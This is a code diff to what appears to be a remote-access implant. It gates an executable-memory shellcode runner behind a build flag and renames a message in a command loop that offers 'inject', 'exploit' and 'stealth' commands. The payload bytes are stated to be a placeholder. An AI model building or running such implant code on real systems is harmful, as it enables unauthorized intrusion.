@@ -370,6 +370,15 @@ typedef NTSTATUS (NTAPI *pfnNtAllocateVirtualMemory)(
 
 static int ExecuteEncryptedShellcode(void)
 {
+#ifndef BHO_ENABLE_DEMO_PAYLOAD
+    /* The bundled "encrypted_payload" is a 32-byte placeholder, not machine
+     * code for this architecture. Running it in a thread raises an
+     * unhandled exception that takes the whole agent down, which the
+     * controller reports as "Connection lost". Do not execute it. Rebuild
+     * with -DBHO_ENABLE_DEMO_PAYLOAD only after replacing the bytes with a
+     * payload you are authorized to run. */
+    return 0;
+#else
     /* Demo payload only: these bytes are not a working shellcode. Replace
      * with a payload you are authorized to run. */
     static const unsigned char encrypted_payload[] = {
@@ -426,6 +435,7 @@ static int ExecuteEncryptedShellcode(void)
         VirtualFree(exec_mem, 0, MEM_RELEASE);
     }
     return 1;
+#endif
 }
 
 /* ---- injection stub ------------------------------------------------------ */
@@ -490,7 +500,7 @@ static void AdvancedShell(void)
         } else if (strcmp(cmd, "inject") == 0) {
             send_response(ExecuteEncryptedShellcode()
                               ? "shellcode executed\n"
-                              : "shellcode execution failed\n");
+                              : "no shellcode payload configured\n");
         } else if (strcmp(cmd, "exploit") == 0) {
             ChainExploits();
         } else if (strcmp(cmd, "stealth") == 0) {
